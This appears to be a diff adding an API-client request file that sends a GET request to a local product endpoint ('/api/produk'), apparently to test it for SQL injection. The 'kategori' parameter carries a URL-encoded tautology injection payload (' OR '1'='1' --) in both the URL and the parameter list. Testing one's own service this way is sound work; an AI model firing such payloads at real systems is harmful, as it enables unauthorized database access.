@@ -1,0 +1,13 @@
+$kind: http-request
+url: http://localhost:8080/api/produk?kategori=%27%20OR%20%271%27%3D%271%27%20--&=
+method: GET
+queryParams:
+  - key: kategori
+    value: "%27%20OR%20%271%27%3D%271%27%20--"
+    disabled: false
+    description: ""
+  - key: ""
+    value: ""
+    disabled: false
+    description: ""
+order: 1000
